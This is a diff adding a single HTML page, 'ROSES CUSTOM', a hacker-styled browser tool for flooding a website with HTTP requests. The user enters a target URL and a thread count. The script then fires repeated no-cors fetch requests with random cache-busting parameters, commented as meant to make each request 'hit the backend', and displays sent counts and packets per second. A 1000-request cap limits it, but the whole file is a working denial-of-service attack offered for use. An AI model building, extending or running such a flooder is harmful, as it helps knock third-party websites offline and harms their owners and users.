@@ -1,0 +1,166 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>ROSES CUSTOM | Execute</title>
+    <style>
+        body { 
+            background-color: #050505;
+            /* Replace the URL below with your actual image path if hosted locally */
+            background-image: url('https://i.imgur.com/your-image-here.jpg'); 
+            background-size: cover;
+            background-position: center;
+            background-attachment: fixed;
+            color: #00ff00; 
+            font-family: 'Courier New', monospace; 
+            margin: 0;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+        }
+        .panel { 
+            border: 2px solid #ff0000; 
+            background: rgba(10, 10, 10, 0.9); 
+            padding: 30px; 
+            width: 450px; 
+            box-shadow: 0 0 25px #ff0000;
+            text-align: center;
+        }
+        h1 { 
+            color: #ff0000; 
+            letter-spacing: 5px; 
+            margin-bottom: 5px;
+            text-shadow: 0 0 10px #ff0000;
+        }
+        .sub-header { color: #00ffff; font-size: 0.8em; margin-bottom: 20px; }
+        input { 
+            background: #000; 
+            border: 1px solid #ff0000; 
+            color: #00ff00; 
+            padding: 10px; 
+            width: 90%; 
+            margin: 10px 0; 
+            outline: none;
+        }
+        .stats { 
+            margin: 15px 0; 
+            font-size: 0.9em; 
+            display: flex; 
+            justify-content: space-around; 
+            border-top: 1px solid #333;
+            padding-top: 10px;
+        }
+        .btn-execute { 
+            background: #ff0000; 
+            color: white; 
+            border: none; 
+            padding: 12px 30px; 
+            cursor: pointer; 
+            font-weight: bold; 
+            text-transform: uppercase;
+        }
+        .btn-stop { 
+            background: #444; 
+            color: white; 
+            border: none; 
+            padding: 12px 30px; 
+            cursor: pointer; 
+            font-weight: bold; 
+            text-transform: uppercase;
+            margin-left: 5px;
+        }
+        #status-display { 
+            margin-top: 15px; 
+            font-size: 0.85em; 
+            color: #ffcc00; 
+            font-style: italic;
+        }
+    </style>
+</head>
+<body>
+
+<div class="panel">
+    <h1>ROSES CUSTOM</h1>
+    <div class="sub-header">EXECUTION AWAITING ROSES CUSTOM READY</div>
+
+    <input type="text" id="target" placeholder="TARGET URL (https://...)">
+    <br>
+    <input type="number" id="threads" placeholder="THREADS (MAX 50)" value="20">
+    
+    <div style="font-size: 0.7em; color: #888;">PACKET LIMIT LOCKED: 1000</div>
+
+    <div class="stats">
+        <div>SENT: <span id="sent-count">0</span></div>
+        <div>PPS: <span id="pps-count">0</span></div>
+    </div>
+
+    <div>
+        <button class="btn-execute" onclick="startExecution()">EXECUTE</button>
+        <button class="btn-stop" onclick="stopExecution()">STOP</button>
+    </div>
+
+    <div id="status-display">System Idle...</div>
+</div>
+
+<script>
+    let isRunning = false;
+    let totalSent = 0;
+    let startTime = 0;
+    const packetLimit = 1000;
+
+    function startExecution() {
+        const target = document.getElementById('target').value;
+        if (!target.startsWith('http')) {
+            alert("Enter valid URL");
+            return;
+        }
+
+        isRunning = true;
+        totalSent = 0;
+        startTime = Date.now();
+        document.getElementById('status-display').innerText = "EXECUTION IN PROGRESS...";
+
+        const threads = parseInt(document.getElementById('threads').value) || 20;
+
+        for (let i = 0; i < threads; i++) {
+            runWorker(target);
+        }
+    }
+
+    async function runWorker(url) {
+        while (isRunning && totalSent < packetLimit) {
+            try {
+                // Generates random query to ensure the packet hits the backend
+                let buster = (url.includes('?') ? '&' : '?') + 'rc=' + Math.random();
+                await fetch(url + buster, { mode: 'no-cors', cache: 'no-cache' });
+                totalSent++;
+                updateUI();
+            } catch (e) {
+                totalSent++; // Count attempt even if network error
+                updateUI();
+            }
+            
+            if (totalSent >= packetLimit) {
+                stopExecution();
+                document.getElementById('status-display').innerText = "LIMIT REACHED: 1000 PACKETS SENT";
+                break;
+            }
+        }
+    }
+
+    function updateUI() {
+        document.getElementById('sent-count').innerText = totalSent;
+        let elapsed = (Date.now() - startTime) / 1000;
+        let pps = Math.floor(totalSent / elapsed) || 0;
+        document.getElementById('pps-count').innerText = pps;
+    }
+
+    function stopExecution() {
+        isRunning = false;
+        document.getElementById('status-display').innerText = "EXECUTION STOPPED";
+    }
+</script>
+
+</body>
+</html>
